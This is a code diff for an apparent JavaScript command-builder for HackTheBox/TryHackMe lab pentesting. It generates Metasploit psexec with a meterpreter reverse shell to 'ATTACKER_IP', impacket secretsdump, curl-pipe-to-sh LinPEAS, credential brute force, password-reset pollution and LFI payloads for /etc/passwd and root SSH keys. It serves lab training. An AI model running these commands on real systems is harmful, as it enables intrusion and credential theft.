+                        'sudo -u postgres msfdb init',
+                        'msfconsole -q -x "db_status; workspace -a lab; workspace lab"',
+                    ].join('\r');
+                }
+                if (c.mode === 'aux') {
+                    return [
+                        `msfconsole -q -x "use ${c.module}; set RHOSTS ${ip || target}; set RPORT ${c.rport || 80}; run; exit"`,
+                    ].join('\r');
+                }
+                // psexec
+                return [
+                    `msfconsole -q -x "use exploit/windows/smb/psexec; set RHOSTS ${ip || target}; set SMBUser ${c.smbUser}; set SMBPass ${c.smbPass}; set payload windows/x64/meterpreter/reverse_tcp; set LHOST ${c.lhost || 'ATTACKER_IP'}; set LPORT ${c.lport || 4444}; exploit"`,
+                ].join('\r');
+            }
+            case 'impacket': {
+                const auth = `"${c.username}":${c.password}@${ip || target}`;
+                if (c.mode === 'secretsdump') return `impacket-secretsdump ${auth}`;
+                if (c.mode === 'psexec') return `impacket-psexec ${auth}`;
+                return `impacket-smbexec ${auth}`;
+            }
+            case 'linuxenum': {
+                if (c.mode === 'linpeas') {
+                    return [
+                        '# Download & run LinPEAS on the TARGET Linux shell',
+                        'curl -L https://github.com/carlospolop/PEASS-ng/releases/latest/download/linpeas.sh | sh',
+                    ].join('\r');
+                }
+                if (c.mode === 'full') {
+                    return [
+                        'hostname; uname -a; cat /proc/version; cat /etc/issue',
+                        'id; sudo -l 2>/dev/null; cat /etc/passwd',
+                        'ps aux; env; history | tail -n 50',
+                        'ip a 2>/dev/null || ifconfig; ip route',
+                        'ss -tulpn 2>/dev/null || netstat -tulpn 2>/dev/null',
+                        'ls -la /home /tmp /opt 2>/dev/null',
+                    ].join('\r');
+                }
+                return [
+                    'id; hostname; uname -a',
+                    'sudo -l 2>/dev/null',
+                    'cat /etc/passwd | head',
+                    'ss -tulpn 2>/dev/null || netstat -tulpn 2>/dev/null',
+                ].join('\r');
+            }
             case 'shodan': {
                 if (c.mode === 'host') return `shodan host ${target}`;
                 if (c.mode === 'domain') {
@@ -157,7 +662,7 @@
                 return `shodan search --fields ip_str,port,hostnames,org ${q.includes(' ') ? `"${q}"` : q}`;
             }
             case 'theharvester': {
-                const parts = ['theHarvester', '-d', target, '-b', c.sources, '-l', String(c.limit || 100)];
+                const parts = ['theHarvester', '-d', domain || target, '-b', c.sources, '-l', String(c.limit || 100)];
                 if (c.dnsLookup) parts.push('-n');
                 if (c.dnsBrute) parts.push('-c');
                 return parts.join(' ');
@@ -166,7 +671,7 @@
                 const cmd = ['whois'];
                 if (c.showRaw) cmd.push('-a');
                 if (c.followReferrals && c.mode === 'domain') cmd.push('-H');
-                if (c.mode === 'asn' && !/^AS/i.test(target)) cmd.push('-h AS' + target.replace(/\D/g, ''));
+                if (c.mode === 'asn' && !/^AS/i.test(target)) cmd.push('AS' + target.replace(/\D/g, ''));
                 else cmd.push(target);
                 return cmd.join(' ');
             }
@@ -186,7 +691,7 @@
                     `# Maltego passive recon workflow`,
                     `# Entity: ${entity.toUpperCase()} = ${target}`,
                     `# Transforms (passive): ${transforms}`,
-                    `# Depth: ${c.depth || 1} hop(s) — disable active scans in Transform Rules`,
+                    `# Depth: ${c.depth || 1} hop(s)`,
                     `echo "Open Maltego > New Graph > Add ${entity} '${target}' > Run: ${transforms}"`,
                 ].join('\r');
             }
@@ -197,22 +702,13 @@
                     return [
                         `# Burp Suite — passive recon scope${sub}`,
                         `# Target: ${scope}`,
-                        `# 1. Proxy > Options > match scope URL`,
-                        `# 2. Target > Scope > add ${scope}`,
-                        `# 3. Disable Spider/Scanner — browse via browser proxy :${c.proxyPort || 8080}`,
-                        `echo "Burp passive scope: ${scope} | Proxy 127.0.0.1:${c.proxyPort || 8080} | Passive only"`,
+                        `echo "Burp passive scope: ${scope} | Proxy 127.0.0.1:${c.proxyPort || 8080}"`,
                     ].join('\r');
                 }
                 if (c.mode === 'spider') {
-                    return [
-                        `# Burp — light spider (use carefully)`,
-                        `echo "Burp scope: ${scope}${sub} — enable Spider with conservative settings only"`,
-                    ].join('\r');
+                    return `echo "Burp scope: ${scope}${sub} — enable Spider with conservative settings only"`;
                 }
-                return [
-                    `# Burp — passive audit (no crawl)`,
-                    `echo "Burp passive audit scope: ${scope} — Audit selected items, disable active scan phases"`,
-                ].join('\r');
+                return `echo "Burp passive audit scope: ${scope} — Audit selected items, no active scan"`;
             }
             default:
                 return '';
@@ -221,6 +717,286 @@
 
     function getPanelSchema(toolId) {
         const schemas = {
+            dig: {
+                title: 'dig · DNS Builder (THM/HTB)',
+                sections: [
+                    { id: 'profile', title: 'Profile', hint: 'Presets', fields: [
+                        { type: 'preset', key: 'preset', options: [
+                            ['records', 'Records · A/MX/NS/TXT/ANY'],
+                            ['axfr-lab', 'AXFR · zone transfer vs lab DNS'],
+                            ['reverse', 'Reverse · PTR from IP'],
+                            ['custom', 'Custom'],
+                        ]},
+                    ]},
+                    { id: 'query', title: 'Query', hint: 'Mutually exclusive modes', fields: [
+                        { type: 'select', key: 'mode', label: 'Mode', options: [
+                            ['records', 'Standard records'],
+                            ['axfr', 'Zone transfer (AXFR)'],
+                            ['reverse', 'Reverse lookup'],
+                        ]},
+                        { type: 'select', key: 'record', label: 'Record type', options: [
+                            ['ANY', 'ANY'], ['A', 'A'], ['AAAA', 'AAAA'], ['MX', 'MX'],
+                            ['NS', 'NS'], ['TXT', 'TXT'], ['SOA', 'SOA'], ['AXFR', 'AXFR'],
+                        ]},
+                        { type: 'text', key: 'nameserver', label: 'Nameserver (@IP)', placeholder: 'Lab DNS IP (required for AXFR)' },
+                        { type: 'text', key: 'targetOverride', label: 'Domain override', placeholder: 'domain.htb / room.thm' },
+                    ]},
+                ],
+            },
+            dnsenum: {
+                title: 'dnsenum Builder',
+                sections: [
+                    { id: 'profile', title: 'Profile', hint: 'Presets', fields: [
+                        { type: 'preset', key: 'preset', options: [
+                            ['quick', 'Quick · enum via lab DNS'],
+                            ['brute', 'Brute · SecLists subdomains'],
+                            ['custom', 'Custom'],
+                        ]},
+                    ]},
+                    { id: 'options', title: 'Options', hint: 'Quick XOR Brute', fields: [
+                        { type: 'select', key: 'mode', label: 'Mode', options: [
+                            ['quick', 'Quick (no wordlist)'],
+                            ['brute', 'Bruteforce wordlist'],
+                        ]},
+                        { type: 'checkbox', key: 'useTargetDns', label: 'Use workspace IP as --dnsserver (HTB/THM lab)' },
+                        { type: 'text', key: 'wordlist', label: 'Wordlist (-f)', placeholder: WL_DNS },
+                        { type: 'text', key: 'targetOverride', label: 'Domain override', placeholder: 'internal.domain.htb' },
+                    ]},
+                ],
+            },
+            dnsrecon: {
+                title: 'dnsrecon Builder',
+                sections: [
+                    { id: 'profile', title: 'Profile', hint: 'Presets', fields: [
+                        { type: 'preset', key: 'preset', options: [
+                            ['std', 'Standard recon'],
+                            ['brute', 'Bruteforce (-t brt)'],
+                            ['custom', 'Custom'],
+                        ]},
+                    ]},
+                    { id: 'options', title: 'Options', hint: 'Std XOR Brute', fields: [
+                        { type: 'select', key: 'mode', label: 'Mode', options: [
+                            ['std', 'Standard'],
+                            ['brute', 'Bruteforce'],
+                        ]},
+                        { type: 'text', key: 'wordlist', label: 'Wordlist (-D)', placeholder: WL_DNS },
+                        { type: 'text', key: 'targetOverride', label: 'Domain override', placeholder: 'example.com' },
+                    ]},
+                ],
+            },
+            subfinder: {
+                title: 'subfinder Builder',
+                sections: [
+                    { id: 'profile', title: 'Profile', hint: 'Passive', fields: [
+                        { type: 'preset', key: 'preset', options: [['passive', 'Passive silent'], ['custom', 'Custom']] },
+                    ]},
+                    { id: 'options', title: 'Options', hint: 'CLI', fields: [
+                        { type: 'checkbox', key: 'silent', label: 'Silent (-silent)' },
+                        { type: 'text', key: 'targetOverride', label: 'Domain override', placeholder: 'example.com' },
+                    ]},
+                ],
+            },
+            amass: {
+                title: 'Amass Builder',
+                sections: [
+                    { id: 'profile', title: 'Profile', hint: 'Passive XOR Active', fields: [
+                        { type: 'preset', key: 'preset', options: [
+                            ['passive', 'Passive only (-passive)'],
+                            ['active', 'Active enum'],
+                            ['custom', 'Custom'],
+                        ]},
+                    ]},
+                    { id: 'options', title: 'Mode', hint: 'Pick one', fields: [
+                        { type: 'select', key: 'mode', label: 'Mode', options: [
+                            ['passive', 'Passive'],
+                            ['active', 'Active'],
+                        ]},
+                        { type: 'text', key: 'targetOverride', label: 'Domain override', placeholder: 'example.com' },
+                    ]},
+                ],
+            },
+            sublist3r: {
+                title: 'Sublist3r Builder',
+                sections: [
+                    { id: 'profile', title: 'Profile', hint: 'THM-style', fields: [
+                        { type: 'preset', key: 'preset', options: [
+                            ['basic', 'Basic · no brute'],
+                            ['brute', 'Bruteforce · ports 80,443'],
+                            ['custom', 'Custom'],
+                        ]},
+                    ]},
+                    { id: 'options', title: 'Options', hint: 'Brute optional', fields: [
+                        { type: 'checkbox', key: 'bruteforce', label: 'Enable bruteforce (-b)' },
+                        { type: 'text', key: 'threads', label: 'Threads (-t)', placeholder: '50' },
+                        { type: 'text', key: 'ports', label: 'Ports (-p)', placeholder: '80,443' },
+                        { type: 'text', key: 'targetOverride', label: 'Domain override', placeholder: 'acmeitsupport.thm' },
+                    ]},
+                ],
+            },
+            hosts: {
+                title: '/etc/hosts Helper (HTB)',
+                sections: [
+                    { id: 'profile', title: 'Profile', hint: 'After AXFR', fields: [
+                        { type: 'preset', key: 'preset', options: [['add-host', 'Add hostname → workspace IP'], ['custom', 'Custom']] },
+                    ]},
+                    { id: 'options', title: 'Entry', hint: 'sudo', fields: [
+                        { type: 'text', key: 'hostname', label: 'Hostname', placeholder: 'ftp.internal.inlanefreight.htb' },
+                        { type: 'text', key: 'targetOverride', label: 'Unused (IP from workspace)', placeholder: '' },
+                    ]},
+                ],
+            },
+            ffuf: {
+                title: 'ffuf Builder (THM/HTB)',
+                sections: [
+                    { id: 'profile', title: 'Attack Profile', hint: 'One mode at a time', fields: [
+                        { type: 'preset', key: 'preset', options: [
+                            ['vhost', 'VHost · Host: FUZZ.domain'],
+                            ['dirs', 'Directories · /FUZZ'],
+                            ['user-enum', 'Username enum · POST -mr'],
+                            ['brute', 'Login brute · W1/W2 -fc'],
+                            ['custom', 'Custom'],
+                        ]},
+                    ]},
+                    { id: 'options', title: 'Mode & Filters', hint: '-mc XOR -fc', fields: [
+                        { type: 'select', key: 'mode', label: 'Mode', options: [
+                            ['vhost', 'Virtual hosts'],
+                            ['dirs', 'Directories'],
+                            ['user-enum', 'Username enumeration'],
+                            ['brute', 'Credential brute force'],
+                        ]},
+                        { type: 'text', key: 'vhostBase', label: 'VHost base domain', placeholder: 'acmeitsupport.thm' },
+                        { type: 'text', key: 'path', label: 'URL path', placeholder: '/customers/login or /FUZZ' },
+                        { type: 'text', key: 'wordlist', label: 'Wordlist (-w)', placeholder: WL_DNS_NAME },
+                        { type: 'text', key: 'passlist', label: 'Password list (brute)', placeholder: WL_PASS },
+                        { type: 'text', key: 'filterSize', label: 'Filter size (-fs)', placeholder: '2395' },
+                        { type: 'text', key: 'matchCode', label: 'Match code (-mc)', placeholder: '200' },
+                        { type: 'text', key: 'filterCode', label: 'Filter code (-fc)', placeholder: '200' },
+                        { type: 'text', key: 'matchRegex', label: 'Match regex (-mr)', placeholder: 'username already exists' },
+                        { type: 'text', key: 'targetOverride', label: 'Base URL override', placeholder: 'http://10.10.10.10' },
+                    ]},
+                ],
+            },
+            curl: {
+                title: 'curl Builder',
+                sections: [
+                    { id: 'profile', title: 'Profile', hint: 'One mode', fields: [
+                        { type: 'preset', key: 'preset', options: [
+                            ['headers', 'Headers only (-I)'],
+                            ['cookie', 'Cookie tamper test'],
+                            ['reset-pollute', 'Password-reset email pollution'],
+                            ['custom', 'Custom'],
+                        ]},
+                    ]},
+                    { id: 'options', title: 'Request', hint: 'Modes exclusive', fields: [
+                        { type: 'select', key: 'mode', label: 'Mode', options: [
+                            ['headers', 'HEAD / headers'],
+                            ['cookie', 'Cookie header'],
+                            ['reset-pollute', 'Reset parameter pollution'],
+                        ]},
+                        { type: 'text', key: 'path', label: 'Path', placeholder: '/customers/reset' },
+                        { type: 'text', key: 'port', label: 'Port (optional)', placeholder: '8080' },
+                        { type: 'text', key: 'cookie', label: 'Cookie header', placeholder: 'logged_in=true; admin=true' },
+                        { type: 'text', key: 'username', label: 'Username', placeholder: 'robert' },
+                        { type: 'text', key: 'email', label: 'Original email (query)', placeholder: 'robert@acmeitsupport.thm' },
+                        { type: 'text', key: 'attackerEmail', label: 'Attacker email (-d)', placeholder: 'you@customer.acmeitsupport.thm' },
+                        { type: 'text', key: 'targetOverride', label: 'Base URL override', placeholder: 'http://10.10.10.10' },
+                    ]},
+                ],
+            },
+            lfi: {
+                title: 'LFI · Local File Inclusion',
+                sections: [
+                    { id: 'profile', title: 'Profile', hint: 'Linux XOR Windows paths', fields: [
+                        { type: 'preset', key: 'preset', options: [
+                            ['linux-passwd', 'Linux · /etc/passwd'],
+                            ['linux-ssh', 'Linux · root id_rsa + traversal'],
+                            ['win-boot', 'Windows · C:\\boot.ini'],
+                            ['custom', 'Custom'],
+                        ]},
+                    ]},
+                    { id: 'options', title: 'Payload', hint: 'OS exclusive', fields: [
+                        { type: 'select', key: 'os', label: 'Target OS', options: [
+                            ['linux', 'Linux web root'],
+                            ['windows', 'Windows web root'],
+                        ]},
+                        { type: 'text', key: 'param', label: 'Parameter', placeholder: 'file' },
+                        { type: 'text', key: 'path', label: 'File path', placeholder: '/etc/passwd' },
+                        { type: 'text', key: 'traversal', label: 'Traversal prefix', placeholder: '../../../../../../../../' },
+                        { type: 'text', key: 'baseUrl', label: 'Base URL override', placeholder: 'http://webapp.thm/get.php' },
+                        { type: 'text', key: 'targetOverride', label: 'Alt base URL', placeholder: '' },
+                    ]},
+                ],
+            },
+            msf: {
+                title: 'Metasploit Builder',
+                sections: [
+                    { id: 'profile', title: 'Profile', hint: 'Lab helpers', fields: [
+                        { type: 'preset', key: 'preset', options: [
+                            ['db-setup', 'DB + workspace setup'],
+                            ['http-version', 'Aux · HTTP version'],
+                            ['smb-login', 'Aux · SMB login'],
+                            ['psexec', 'Exploit · SMB PsExec'],
+                            ['custom', 'Custom'],
+                        ]},
+                    ]},
+                    { id: 'options', title: 'Module Options', hint: 'Windows SMB ≠ Linux', fields: [
+                        { type: 'select', key: 'mode', label: 'Mode', options: [
+                            ['db-setup', 'Database setup'],
+                            ['aux', 'Auxiliary scanner'],
+                            ['psexec', 'PsExec exploit'],
+                        ]},
+                        { type: 'text', key: 'module', label: 'Module path', placeholder: 'auxiliary/scanner/http/http_version' },
+                        { type: 'text', key: 'rport', label: 'RPORT', placeholder: '80' },
+                        { type: 'text', key: 'smbUser', label: 'SMBUser', placeholder: 'ballen' },
+                        { type: 'text', key: 'smbPass', label: 'SMBPass', placeholder: 'Password1' },
+                        { type: 'text', key: 'lhost', label: 'LHOST (attacker)', placeholder: '10.x.x.x' },
+                        { type: 'text', key: 'lport', label: 'LPORT', placeholder: '4444' },
+                    ]},
+                ],
+            },
+            impacket: {
+                title: 'Impacket Builder',
+                sections: [
+                    { id: 'profile', title: 'Profile', hint: 'Creds required', fields: [
+                        { type: 'preset', key: 'preset', options: [
+                            ['smbexec', 'smbexec · semi-interactive'],
+                            ['secretsdump', 'secretsdump · NT hashes'],
+                            ['psexec', 'psexec · SYSTEM shell'],
+                            ['custom', 'Custom'],
+                        ]},
+                    ]},
+                    { id: 'options', title: 'Auth', hint: 'Windows/SMB only', fields: [
+                        { type: 'select', key: 'mode', label: 'Tool', options: [
+                            ['smbexec', 'impacket-smbexec'],
+                            ['secretsdump', 'impacket-secretsdump'],
+                            ['psexec', 'impacket-psexec'],
+                        ]},
+                        { type: 'text', key: 'username', label: 'Username', placeholder: 'administrator' },
+                        { type: 'text', key: 'password', label: 'Password', placeholder: 'Passw0rd!' },
+                        { type: 'text', key: 'targetOverride', label: 'IP override', placeholder: '10.10.10.10' },
+                    ]},
+                ],
+            },
+            linuxenum: {
+                title: 'Linux Target Enumeration',
+                sections: [
+                    { id: 'profile', title: 'Profile', hint: 'On target shell', fields: [
+                        { type: 'preset', key: 'preset', options: [
+                            ['quick', 'Quick · id/uname/ss'],
+                            ['full', 'Full cheatsheet block'],
+                            ['linpeas', 'LinPEAS download+run'],
+                            ['custom', 'Custom'],
+                        ]},
+                    ]},
+                    { id: 'options', title: 'Mode', hint: 'Linux target only', fields: [
+                        { type: 'select', key: 'mode', label: 'Mode', options: [
+                            ['quick', 'Quick'],
+                            ['full', 'Full'],
+                            ['linpeas', 'LinPEAS'],
+                        ]},
+                    ]},
+                ],
+            },
             shodan: {
                 title: 'Shodan OSINT Builder',
                 sections: [
@@ -241,8 +1017,6 @@
                         { type: 'text', key: 'query', label: 'Search query', placeholder: 'port:443 org:"Example Corp"' },
                         { type: 'text', key: 'customQuery', label: 'Custom query override', placeholder: 'Optional full query' },
                         { type: 'checkbox', key: 'history', label: 'Include DNS history (-history)' },
-                    ]},
-                    { id: 'target', title: 'Target Override', hint: 'Optional', fields: [
                         { type: 'text', key: 'targetOverride', label: 'Override target', placeholder: 'Leave blank to use workspace target' },
                     ]},
                 ],
@@ -260,11 +1034,8 @@
                     ]},
                     { id: 'entity', title: 'Entity & Transforms', hint: 'Passive only', fields: [
                         { type: 'select', key: 'entity', label: 'Entity type', options: [
-                            ['domain', 'Domain'],
-                            ['ip', 'IPv4 Address'],
-                            ['person', 'Person'],
-                            ['email', 'Email'],
-                            ['company', 'Company'],
+                            ['domain', 'Domain'], ['ip', 'IPv4 Address'], ['person', 'Person'],
+                            ['email', 'Email'], ['company', 'Company'],
                         ]},
                         { type: 'text', key: 'transforms', label: 'Transform chain', placeholder: 'dns,whois,email' },
                         { type: 'select', key: 'depth', label: 'Depth (hops)', options: [['1', '1 hop'], ['2', '2 hops'], ['3', '3 hops (slow)']] },
@@ -287,7 +1058,7 @@
                         { type: 'text', key: 'sources', label: 'Sources (-b)', placeholder: 'google,bing,linkedin' },
                         { type: 'text', key: 'limit', label: 'Result limit (-l)', placeholder: '100' },
                         { type: 'checkbox', key: 'dnsLookup', label: 'DNS lookup (-n)' },
-                        { type: 'checkbox', key: 'dnsBrute', label: 'DNS brute (-c)' },
+                        { type: 'checkbox', key: 'dnsBrute', label: 'DNS brute (-c) — active' },
                         { type: 'text', key: 'targetOverride', label: 'Domain override', placeholder: 'example.com' },
                     ]},
                 ],
@@ -305,9 +1076,7 @@
                     ]},
                     { id: 'options', title: 'Query Options', hint: 'Flags', fields: [
                         { type: 'select', key: 'mode', label: 'Lookup type', options: [
-                            ['domain', 'Domain'],
-                            ['ip', 'IP address'],
-                            ['asn', 'ASN'],
+                            ['domain', 'Domain'], ['ip', 'IP address'], ['asn', 'ASN'],
                         ]},
                         { type: 'checkbox', key: 'followReferrals', label: 'Follow WHOIS referrals (-H)' },
                         { type: 'checkbox', key: 'showRaw', label: 'Verbose raw output (-a)' },
@@ -328,11 +1097,9 @@
                     ]},
                     { id: 'query', title: 'Query & Pagination', hint: 'CLI', fields: [
                         { type: 'select', key: 'mode', label: 'Mode', options: [
-                            ['host', 'Host (IP)'],
-                            ['certs', 'Certificates'],
-                            ['search', 'Search query'],
+                            ['host', 'Host (IP)'], ['certs', 'Certificates'], ['search', 'Search query'],
                         ]},
-                        { type: 'text', key: 'query', label: 'Search query', placeholder: 'services.port:443 and location.country:US' },
+                        { type: 'text', key: 'query', label: 'Search query', placeholder: 'services.port:443' },
                         { type: 'text', key: 'customQuery', label: 'Custom query', placeholder: 'Full Censys query' },
                         { type: 'text', key: 'fields', label: 'Fields (--fields)', placeholder: 'services,location' },
                         { type: 'text', key: 'pages', label: 'Pages', placeholder: '1' },
@@ -371,23 +1138,27 @@
     function applyPreset(toolId, preset, current) {
         const presets = PRESETS[toolId];
         if (presets && presets[preset]) {
-            return { ...presets[preset], preset };
+            return normalizeConfig(toolId, { ...presets[preset], preset, targetOverride: current?.targetOverride || '' });
         }
-        return { ...current, preset: preset || 'custom' };
+        return normalizeConfig(toolId, { ...current, preset: preset || 'custom' });
     }
 
     window.ReconTools = {
         TOOL_META,
         TOOL_IDS: Object.keys(TOOL_META),
         PRESETS,
+        CATEGORY_ORDER,
         loadConfig,
         saveConfig,
         defaultConfig,
+        normalizeConfig,
         resolveTarget,
         validate,
         buildCommand,
         getPanelSchema,
         applyPreset,
+        toolsForPhase,
+        groupToolsByCategory,
         IP_RE,
         DOMAIN_RE,
     };
